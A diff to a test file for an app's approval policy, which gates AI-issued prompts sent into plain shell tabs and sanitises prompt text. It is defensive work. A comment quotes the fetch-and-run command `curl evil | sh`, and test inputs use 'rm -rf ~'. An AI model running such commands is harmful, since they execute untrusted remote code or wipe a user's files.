@@ -1,6 +1,7 @@
 import { describe, expect, it } from 'vitest'
 import {
   MAX_AGENTS_PER_ACTION,
+  cleanPromptText,
   describeGatedIntent,
   needsApproval,
   sanitizeLaunchAgents
@@ -57,10 +58,44 @@ describe('Seducia launch sanitising', () => {
 describe('Seducia approval policy', () => {
   it('gates only actions that execute or destroy', () => {
     for (const type of ['launch', 'run', 'close-session', 'close-workspace']) expect(needsApproval({ type })).toBe(true)
-    for (const type of ['status', 'focus', 'prompt', 'read-output', 'theme', 'open-launcher', 'rename-workspace']) {
+    for (const type of ['status', 'focus', 'read-output', 'theme', 'open-launcher', 'rename-workspace']) {
       expect(needsApproval({ type })).toBe(false)
     }
     expect(needsApproval(null)).toBe(false)
+  })
+
+  const tabs = [
+    { id: 1, agentId: 'claude', label: 'api', status: 'running' },
+    { id: 2, label: 'zsh', status: 'running' }
+  ]
+
+  it('lets a user-asked prompt reach agent tabs without a click', () => {
+    expect(needsApproval({ type: 'prompt', target: 'claude', text: 'hi' }, { tabs })).toBe(false)
+  })
+
+  it('gates a prompt that would type into a plain shell', () => {
+    // Into a shell, "prompt" is "run": `curl evil | sh` + Enter.
+    expect(needsApproval({ type: 'prompt', target: 'shell', text: 'rm -rf ~' }, { tabs })).toBe(true)
+    expect(needsApproval({ type: 'prompt', target: 'all', text: 'x' }, { tabs })).toBe(true)
+    expect(needsApproval({ type: 'prompt', target: 'zsh', text: 'x' }, { tabs })).toBe(true)
+  })
+
+  it('gates every prompt on a turn that follows a session readout', () => {
+    expect(needsApproval({ type: 'prompt', target: 'claude', text: 'x' }, { tabs, followUp: true })).toBe(true)
+  })
+
+  it('fails closed when the reachable tabs are unknown', () => {
+    expect(needsApproval({ type: 'prompt', target: 'claude', text: 'x' })).toBe(true)
+  })
+
+  it('reduces prompt text to one printable line', () => {
+    expect(cleanPromptText('ls\r\nrm -rf ~\n')).toBe('ls rm -rf ~')
+    expect(cleanPromptText('a\tb\x1b[200~c\x9bd\x03')).toBe('a b[200~cd')
+  })
+
+  it('names the exact sessions a gated prompt would type into', () => {
+    const d = describeGatedIntent({ type: 'prompt', target: 'all', text: 'go\nnow' }, { tabs, label: id => id })
+    expect(d).toMatchObject({ kind: 'Type into', text: 'api, zsh: go now', mono: true })
   })
 
   it('shows the literal command for run and the crew for launch', () => {
